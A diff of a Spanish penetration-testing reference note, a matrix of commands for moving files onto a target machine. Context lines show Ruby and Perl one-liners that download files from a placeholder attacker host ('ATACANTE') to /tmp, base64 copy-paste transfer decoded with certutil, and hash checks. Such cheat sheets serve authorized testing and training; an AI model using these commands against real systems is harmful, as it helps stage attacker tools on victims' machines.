@@ -10,8 +10,7 @@ tags:
 
 # Transferencia de archivos - matriz de referencia
 
-> [!info] Referencia pura, no un zettel
-> Comandos para **traer** un archivo al objetivo (ingress). El criterio —qué canal según el entorno— vive en [[MOC - Transferencia de archivos]] y [[Traer herramientas al objetivo]]. Para sacar datos, [[Exfiltración - matriz de referencia]]; para hablar con un servicio FTP puntual, [[FTP - matriz de referencia]].
+Comandos para **traer** un archivo al objetivo (ingress). Para sacar datos, [[Exfiltración - matriz de referencia]]; para hablar con un servicio FTP puntual, [[FTP - matriz de referencia]].
 
 `ATACANTE` es tu IP; `OBJETIVO` la víctima; `ARCHIVO` el archivo a transferir.
 
@@ -78,7 +77,6 @@ Cuando el objetivo no tiene cliente HTTP pero sí un runtime. Python es el que m
 | Ruby | `ruby -e 'require "net/http";File.write("/tmp/ARCHIVO",Net::HTTP.get(URI.parse("http://ATACANTE/ARCHIVO")))'` |
 | Perl | `perl -e 'use LWP::Simple;getstore("http://ATACANTE/ARCHIVO","/tmp/ARCHIVO");'` |
 
-
 ## Sin ninguna utilidad de red — base64 por copiar y pegar
 Cuando solo hay una consola (shell restringida, sin salida de red).
 
@@ -88,7 +86,6 @@ Cuando solo hay una consola (shell restringida, sin salida de red).
 | Decodificar (objetivo Linux) | `echo 'BASE64' \| base64 -d > /tmp/ARCHIVO` |
 | Decodificar (objetivo Windows) | `certutil -decode ARCHIVO.b64 ARCHIVO.exe` |
 
-
 ## Verificar que llegó entero
 Comparar el hash a ambos lados antes de ejecutar.
 
@@ -97,7 +94,6 @@ Comparar el hash a ambos lados antes de ejecutar.
 | Linux | `sha256sum ARCHIVO` | `md5sum ARCHIVO` |
 | Windows (PowerShell) | `Get-FileHash ARCHIVO.exe -Algorithm SHA256` | `Get-FileHash ARCHIVO.exe -Algorithm MD5` |
 | Windows (sin PowerShell) | `certutil -hashfile ARCHIVO.exe SHA256` | `certutil -hashfile ARCHIVO.exe MD5` |
-
 
 ## Errores frecuentes
 
